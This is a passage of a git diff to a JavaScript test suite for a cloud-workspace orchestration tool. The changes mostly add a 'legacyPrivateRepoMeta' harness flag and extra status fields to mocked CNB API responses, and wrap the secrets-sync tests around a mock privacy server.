+          if (req.method === 'cnb/sync_secrets') return cnbSyncSecretsOk(req.params);
           if (req.method === 'cnb/bootstrap_repo') {
             if (timeoutBootstrap) {
               h6aCapturedLease = req.params?.leaseToken
@@ -11142,6 +11479,7 @@ test('v0.5.8 Group 6 (P1-1..P1-4专项): opDown expectedGen & KV_WRITE_FAILED pr
 
     let midHandoverOldTokenRejected = false;
     const h6bVm = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: sharedE2eKv,
       kvFetchOverride: async (init) => {
         const m = String(init?.method || 'GET').toUpperCase();
@@ -11167,7 +11505,7 @@ test('v0.5.8 Group 6 (P1-1..P1-4专项): opDown expectedGen & KV_WRITE_FAILED pr
           }
           return { ok: true, result: { status: 404, body: '{}' } };
         }
-        if (req.method === 'cnb/sync_secrets') return { ok: true, result: { ok: true, synced: true } };
+        if (req.method === 'cnb/sync_secrets') return cnbSyncSecretsOk(req.params);
         if (req.method === 'cnb/bootstrap_repo') {
           // While h6b owns the new generation, verify h6a's old leaseToken is rejected with INIT_OWNERSHIP_CONFLICT!
           try {
@@ -11280,46 +11618,57 @@ test('v0.5.8 Group 6 (P1-1..P1-4专项): opDown expectedGen & KV_WRITE_FAILED pr
     execFileSync('git', ['push', 'origin', 'HEAD:refs/heads/main'], { cwd: seedDir });
     // Also create decoy branch feature/main
     execFileSync('git', ['push', 'origin', 'HEAD:refs/heads/feature/main'], { cwd: seedDir });
-
-    await assert.rejects(
-      () =>
-        workerMod.opCnbSyncSecrets(
-          {
-            secretsRepo: 'acme/secrets',
-            secretsFile: 'clouddive.yml',
-            branch: 'main',
-            allowSlugs: ['acme/desk'],
-            apiTokenOnly: true,
-            _testGitBaseUrl: `file://${gitBase}`,
-            _testSkipAnonymousCheck: true,
-            _testBeforePush: () => {
-              // Advance remote refs/heads/main concurrently right before push -> --force-with-lease MUST reject!
-              fs.writeFileSync(path.join(seedDir, 'README.md'), 'concurrent-commit\n');
-              execFileSync('git', ['add', 'README.md'], { cwd: seedDir });
-              execFileSync('git', ['commit', '-m', 'concurrent'], { cwd: seedDir });
-              execFileSync('git', ['push', 'origin', 'HEAD:refs/heads/main'], { cwd: seedDir });
+    const mockCnb11560 = await startMockCnbPrivacyServer({ 'acme/desk': 'desk-11560', 'acme/secrets': 'sec-11560' });
+    let okSyncSec;
+    try {
+      await assert.rejects(
+        () =>
+          workerMod.opCnbSyncSecrets(
+            {
+              secretsRepo: 'acme/secrets',
+              secretsFile: 'clouddive.yml',
+              branch: 'main',
+              allowSlugs: ['acme/desk'],
+              runnerRepo: 'acme/desk',
+              expectedRunnerRepoStableId: 'desk-11560',
+              apiTokenOnly: true,
+              _testApiEndpoint: mockCnb11560.endpoint,
+              _testGitBaseUrl: `file://${gitBase}`,
+              _testSkipAnonymousCheck: true,
+              _testBeforePush: () => {
+                // Advance remote refs/heads/main concurrently right before push -> --force-with-lease MUST reject!
+                fs.writeFileSync(path.join(seedDir, 'README.md'), 'concurrent-commit\n');
+                execFileSync('git', ['add', 'README.md'], { cwd: seedDir });
+                execFileSync('git', ['commit', '-m', 'concurrent'], { cwd: seedDir });
+                execFileSync('git', ['push', 'origin', 'HEAD:refs/heads/main'], { cwd: seedDir });
+              },
             },
-          },
-          { cnb_git_token: 'tok-sec-git', gateway_sync_token: 'gw-sync-token-1234567890' },
-          { fromStdio: false },
-        ),
-      /stale info|rejected|failed/i,
-      'cnb/sync_secrets --force-with-lease MUST reject push when remote branch advanced concurrently',
-    );
-    // Without concurrent race, sync succeeds cleanly!
-    const okSyncSec = await workerMod.opCnbSyncSecrets(
-      {
-        secretsRepo: 'acme/secrets',
-        secretsFile: 'clouddive.yml',
-        branch: 'main',
-        allowSlugs: ['acme/desk'],
-        apiTokenOnly: true,
-        _testGitBaseUrl: `file://${gitBase}`,
-        _testSkipAnonymousCheck: true,
-      },
-      { cnb_git_token: 'tok-sec-git', gateway_sync_token: 'gw-sync-token-1234567890' },
-      { fromStdio: false },
-    );
+            { cnb_git_token: 'tok-sec-git', gateway_sync_token: 'gw-sync-token-1234567890' },
+            { fromStdio: false },
+          ),
+        /stale info|rejected|failed/i,
+        'cnb/sync_secrets --force-with-lease MUST reject push when remote branch advanced concurrently',
+      );
+      // Without concurrent race, sync succeeds cleanly!
+      okSyncSec = await workerMod.opCnbSyncSecrets(
+        {
+          secretsRepo: 'acme/secrets',
+          secretsFile: 'clouddive.yml',
+          branch: 'main',
+          allowSlugs: ['acme/desk'],
+          runnerRepo: 'acme/desk',
+          expectedRunnerRepoStableId: 'desk-11560',
+          apiTokenOnly: true,
+          _testApiEndpoint: mockCnb11560.endpoint,
+          _testGitBaseUrl: `file://${gitBase}`,
+          _testSkipAnonymousCheck: true,
+        },
+        { cnb_git_token: 'tok-sec-git', gateway_sync_token: 'gw-sync-token-1234567890' },
+        { fromStdio: false },
+      );
+    } finally {
+      await mockCnb11560.close();
+    }
     assert.equal(okSyncSec.ok, true);
     assert.equal(okSyncSec.synced, true);
 
@@ -11503,6 +11852,9 @@ test('v0.5.9 Group 1 (P0-1): opUp requireBaseline blocks POST /runtime/mode & AI
             status: 200,
             body: JSON.stringify({
               ok: true,
+              sn: 'sn-59-1',
+              repo: 'acme/p59-1',
+              ready: true,
               cpus: 4,
               autoOverlay: true,
               ...(statusHasMode
@@ -11958,6 +12310,7 @@ test('v0.5.9 Group 4 (P0-4 + Constraints 3 & 4): real runtime+plugin cross-scope
     let online4a = false;
     const sentRevokeBodies4a = [];
     const h4a = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-4a',
@@ -12037,6 +12390,7 @@ test('v0.5.9 Group 4 (P0-4 + Constraints 3 & 4): real runtime+plugin cross-scope
 
     const mkHarness4b = () =>
       createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: sharedKv4b,
         kvFetchOverride: async (init) => {
           const m = String(init.method || 'GET').toUpperCase();
@@ -12159,6 +12513,7 @@ test('v0.5.9 Group 4 (P0-4 + Constraints 3 & 4): real runtime+plugin cross-scope
     // 4c: Legacy gateway lacking scopedHostKeyFence: true, monotonicRevokeWatermarks: true -> 0 POST /chat/config, preserves pending, reports GATEWAY_FENCE_UNSUPPORTED!
     let legacyChatPosts = 0;
     const hOldGw = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-oldgw',
@@ -12224,6 +12579,7 @@ test('v0.5.9 Group 4 (P0-4 + Constraints 3 & 4): real runtime+plugin cross-scope
           return { ok: true, status: 200, body: '{}' };
         };
         const hBk = createBrainHarness({
+          legacyPrivateRepoMeta: true,
           kvInitial: {
             default_backend: 'cnb',
             defaultProfileId: profId,
@@ -12296,6 +12652,7 @@ test('v0.5.9 Group 4 (P0-4 + Constraints 3 & 4): real runtime+plugin cross-scope
     );
     const gwClearReplies4e = [];
     const h4e = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-4e',
@@ -12330,6 +12687,9 @@ test('v0.5.9 Group 4 (P0-4 + Constraints 3 & 4): real runtime+plugin cross-scope
       nodeHandler: async (req) => {
         if (req.method === 'vault/proxy_fetch') {
           const u = String(req.params.url || '');
+          if (u === 'https://api.cnb.cool/acme/p4e') {
+            return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ id: 'cnb-p4e', visibility_level: 'Private', default_branch: 'main' }) } };
+          }
           if (u.startsWith('https://api.cnb.cool/workspace/list')) {
             return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-4e', slug: 'acme/p4e', branch: 'main', status: 'running', business_id: 'biz-4e' }], total: 1, has_more: false }) } };
           }
@@ -12389,6 +12749,7 @@ test('v0.5.9 Group 5 (P0-5 + Constraint 5): CNB full-status listing (no status=r
   let revokesB = 0;
   let round5 = 1; // 1: A running, B closed; 2: A running (already cleared!), B running -> only B revoked -> settles!
   const h5 = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'p-5u',
@@ -12449,6 +12810,7 @@ test('v0.5.9 Group 5 (P0-5 + Constraint 5): CNB full-status listing (no status=r
   // 5b: Even if offline B is ALREADY in clearedSns, presence of unknown-status instance C sets coverageComplete=false ->
   //     hard veto MUST refuse to settle pending_ai_revocations!
   const hUnk = createBrainHarness({
+    legacyPrivateRepoMeta: true,
     kvInitial: {
       default_backend: 'cnb',
       defaultProfileId: 'p-unk',
@@ -12532,6 +12894,7 @@ test('v0.5.9 Group 6 (P1-1..P1-3 + P2专项): settlement KV_WRITE_FAILED isolati
         let kvPutIdx = 0;
         let p2PutAttemptedAfterQuarantine = 0;
         const hIsoSettle = createBrainHarness({
+          legacyPrivateRepoMeta: true,
           strictKvLock: true,
           kvInitial: {
             default_backend: 'cnb',
@@ -12612,6 +12975,7 @@ test('v0.5.9 Group 6 (P1-1..P1-3 + P2专项): settlement KV_WRITE_FAILED isolati
     // ---- 6b (P1-1): List failure preserves original gen & clearedSns; true new clear creates fresh gen & resets clearedSns: [] ----
     let failListNow = true;
     const hListKeep = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-lk',
@@ -12651,6 +13015,7 @@ test('v0.5.9 Group 6 (P1-1..P1-3 + P2专项): settlement KV_WRITE_FAILED isolati
     // ---- 6c (P1-1): opDown snapshots preDeletePendingGen BEFORE listRunningWorkspaces so pending added DURING list is NEVER settled ----
     let dnListKvRef = null;
     const hDnPreList = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-dn-pre',
@@ -12949,6 +13314,7 @@ test('v0.5.10 Group 1: dual-VM settled cloud sync vs hybrid re-enable same key K
 
     const mkH1a = () =>
       createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: sharedKv1a,
         kvFetchOverride: async (init) => {
           const m = String(init.method || 'GET').toUpperCase();
@@ -13084,6 +13450,7 @@ test('v0.5.10 Group 1: dual-VM settled cloud sync vs hybrid re-enable same key K
     );
 
     const h1b = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         _kvRev: 1,
         host_inject_seq: 1,
@@ -13284,6 +13651,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
     let pushCalls = 0;
     let chatCallIdx = 0;
     const h2a1 = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-2a1',
@@ -13314,7 +13682,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
         if (u === 'https://api.cnb.cool/acme/p2a1') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
         if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-2a1', slug: 'acme/p2a1', branch: 'main', status: 'running', business_id: 'biz-2a1' }], total: 1, has_more: false }) };
         if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-2a1', modeEpoch: 1 } }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-2a1', repo: 'acme/p2a1', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-2a1', modeEpoch: 1 } }) };
         if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-2a1', viewerPath: '/viewer?ticket=tk-2a1' }) };
         if (u.endsWith('/chat/config') && m === 'POST') {
           chatCallIdx += 1;
@@ -13345,6 +13713,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
     let postModeCalls = 0;
     let pushCalls = 0;
     const hLatch = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-latch',
@@ -13372,7 +13741,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
         if (u === 'https://api.cnb.cool/acme/platch') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
         if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-latch', slug: 'acme/platch', branch: 'main', status: 'running', business_id: 'biz-latch' }], total: 1, has_more: false }) };
         if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-l', modeEpoch: 1 } }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-latch', repo: 'acme/platch', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-l', modeEpoch: 1 } }) };
         if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-l', viewerPath: '/viewer?ticket=tk-l' }) };
         if (u.endsWith('/chat/config') && m === 'POST') {
           chatCalls += 1;
@@ -13405,6 +13774,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
     let postModeWm = 0;
     let pushWm = 0;
     const hWm = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-wm',
@@ -13427,7 +13797,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
         if (u === 'https://api.cnb.cool/acme/pwm') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
         if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-wm', slug: 'acme/pwm', branch: 'main', status: 'running', business_id: 'biz-wm' }], total: 1, has_more: false }) };
         if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-wm', modeEpoch: 1 } }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-wm', repo: 'acme/pwm', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-wm', modeEpoch: 1 } }) };
         if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-wm', viewerPath: '/viewer?ticket=tk-wm' }) };
         if (u.endsWith('/chat/config') && m === 'POST') {
           return {
@@ -13459,6 +13829,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
   {
     let kv2cRef = null;
     const h2c = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-2c',
@@ -13495,6 +13866,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
   // ---- 2d: Targeted legacy single-object migration preserves kind, scope, allInstances:false, targetSns, clearedSns, gen ----
   {
     const h2d = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-2d',
@@ -13538,6 +13910,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
     await gwSecrets2e.updateConfig({ provider: 'cnb', model: 'hunyuan', hostKeySource: 'scope:default', hostKeyGen: 0, hostInjectSeq: 2 }, { managedByHost: true });
     let postMode2e = 0;
     const h2e = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-2e',
@@ -13562,7 +13935,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
         if (u === 'https://api.cnb.cool/acme/p2e') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
         if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-2e', slug: 'acme/p2e', branch: 'main', status: 'running', business_id: 'biz-2e' }], total: 1, has_more: false }) };
         if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { ...gwMode2e } }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-2e', repo: 'acme/p2e', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { ...gwMode2e } }) };
         if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-2e', viewerPath: '/viewer?ticket=tk-2e' }) };
         if (u.endsWith('/chat/config') && m === 'POST') {
           const body = JSON.parse(req.body || '{}');
@@ -13614,6 +13987,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
     const sent2f = [];
     let postMode2f = 0;
     const h2f = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-2f',
@@ -13635,7 +14009,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
         if (u === 'https://api.cnb.cool/acme/p2f') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
         if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-2f', slug: 'acme/p2f', branch: 'main', status: 'running', business_id: 'biz-2f' }], total: 1, has_more: false }) };
         if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-2f', modeEpoch: 1 } }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-2f', repo: 'acme/p2f', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'boot-2f', modeEpoch: 1 } }) };
         if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-2f', viewerPath: '/viewer?ticket=tk-2f' }) };
         if (u.endsWith('/chat/config') && m === 'POST') {
           sent2f.push(JSON.parse(req.body || '{}'));
@@ -13666,6 +14040,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
     let chatPosts2g = 0;
     let pushPosts2g = 0;
     const h2g = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         host_inject_seq: 0,
         default_backend: 'cnb',
@@ -13686,7 +14061,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
         if (u === 'https://api.cnb.cool/acme/p2g') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
         if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-2g', slug: 'acme/p2g', branch: 'main', status: 'running', business_id: 'biz-2g' }], total: 1, has_more: false }) };
         if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, modeBootId: 'boot-2g', modeEpoch: 1 } }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-2g', repo: 'acme/p2g', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, modeBootId: 'boot-2g', modeEpoch: 1 } }) };
         if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-2g', viewerPath: '/viewer?ticket=tk-2g' }) };
         if (u.endsWith('/runtime/mode') && m === 'GET') return { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, modeBootId: 'boot-2g', modeEpoch: 1 } }) };
         if (u.endsWith('/runtime/mode') && m === 'POST') return { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, modeBootId: 'boot-2g', modeEpoch: 2 } }) };
@@ -13714,6 +14089,7 @@ test('v0.5.10 Group 2: multi-obligation order swap (E->E+1->E+2 vs fail/stale on
   {
     let kv2hRef = null;
     const h2h = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-2h',
@@ -14065,6 +14441,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
     {
       const revokedBiz = [];
       const hCase = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'cnb',
           defaultProfileId: 'p-case',
@@ -14142,6 +14519,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
     ]) {
       const revokedSns = [];
       const hVeto = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'cnb',
           defaultProfileId: 'p-veto',
@@ -14194,6 +14572,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
       ['Deleted', true],
     ]) {
       const hGhState = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'github',
           defaultProfileId: 'p-ghst',
@@ -14304,6 +14683,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
       let kvPutsPc = 0;
       let workerCallsPc = 0;
       const hPc = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'cnb',
           defaultProfileId: 'p-pc',
@@ -14410,6 +14790,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
     {
       let cloudModePosts = 0;
       const h503 = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'cnb',
           defaultProfileId: 'p-503',
@@ -14422,7 +14803,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
           if (u === 'https://api.cnb.cool/acme/p503') return { ok: true, status: 200, body: JSON.stringify({ visibility_level: 'Private' }) };
           if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-503', slug: 'acme/p503', branch: 'main', status: 'running', business_id: 'biz-503' }], total: 1, has_more: false }) };
           if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, runtime: true }) };
-          if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-503', modeEpoch: 1 } }) };
+          if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, sn: 'sn-503', repo: 'acme/p503', ready: true, cpus: 4, autoOverlay: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-503', modeEpoch: 1 } }) };
           if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ticket: 'tk-503', viewerPath: '/viewer?ticket=tk-503' }) };
           if (u.endsWith('/runtime/mode') && m === 'GET') return { ok: true, status: 200, body: JSON.stringify({ ok: true, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-503', modeEpoch: 1 } }) };
           if (u.endsWith('/chat/config') && m === 'POST') return { ok: false, status: 503, body: JSON.stringify({ ok: false, error: 'gw 503' }) };
@@ -14447,6 +14828,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
     {
       let return412 = true;
       const h412 = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         strictKvLock: true,
         kvInitial: { _kvRev: 2, default_backend: 'cnb', auto_overlay: true, profiles: [] },
         kvFetchOverride: async (init) => {
@@ -14480,6 +14862,7 @@ test('v0.5.10 Group 4: listing validation-before-dedup (Running/spaces, missing 
       ['ui/clear_scope_chat_api_key', 'ui/clear_scope_chat_api_key', { scope: 'iso-inc' }, 'iso-inc', true],
     ]) {
       const hInc = createBrainHarness({
+        legacyPrivateRepoMeta: true,
         kvInitial: {
           default_backend: 'cnb',
           defaultProfileId: 'p-inc',
@@ -14578,6 +14961,7 @@ test('v0.5.11 Group 1 (P0-1 + P0-7 + P1-A + P1-B filtered targeted): preListElig
     };
     let hP01 = null;
     hP01 = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p01',
@@ -14725,6 +15109,7 @@ test('v0.5.11 Group 1 (P0-1 + P0-7 + P1-A + P1-B filtered targeted): preListElig
     let aiInjects = 0;
     const revokePayloads = [];
     const hP07 = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p07',
@@ -14852,6 +15237,7 @@ test('v0.5.11 Group 1 (P0-1 + P0-7 + P1-A + P1-B filtered targeted): preListElig
     let singleModePosts = 0;
     let singleAiInjects = 0;
     const hP07Single = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p07s',
@@ -14922,6 +15308,7 @@ test('v0.5.11 Group 1 (P0-1 + P0-7 + P1-A + P1-B filtered targeted): preListElig
     let ctrlModePosts = 0;
     let ctrlAiInjects = 0;
     const hP07Control = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p07c',
@@ -14998,6 +15385,7 @@ test('v0.5.11 Group 1 (P0-1 + P0-7 + P1-A + P1-B filtered targeted): preListElig
     let snARevokeReqs1a = 0;
     let snBRevokeReqs1a = 0;
     const hP1a = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-p1a',
@@ -15089,6 +15477,7 @@ test('v0.5.11 Group 1 (P0-1 + P0-7 + P1-A + P1-B filtered targeted): preListElig
   //     individually receive real watermarkRecorded===true receipts, while allInstances obligation stays vetoed! ----
   {
     const hFilt = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'cnb',
         defaultProfileId: 'p-filt',
@@ -15205,6 +15594,7 @@ test('v0.5.11 Group 2 (P0-2 + P2 listing conflicts): GitHub conflicted Shutdown+
     let injectCalls = 0;
     let kvPuts = 0;
     const hP02 = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'github',
         defaultProfileId: 'p-p02',
@@ -15300,6 +15690,7 @@ test('v0.5.11 Group 2 (P0-2 + P2 listing conflicts): GitHub conflicted Shutdown+
     let gatewayCalls = 0;
     let detailGets = 0;
     const hDet = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: 'github',
         defaultProfileId: 'p-det',
@@ -15391,6 +15782,7 @@ test('v0.5.11 Group 2 (P0-2 + P2 listing conflicts): GitHub conflicted Shutdown+
   for (const [label, backend, repo, payload] of conflictVectors) {
     let gwRevokes = 0;
     const hConf = createBrainHarness({
+      legacyPrivateRepoMeta: true,
       kvInitial: {
         default_backend: backend,
         defaultProfileId: 'p-conf',
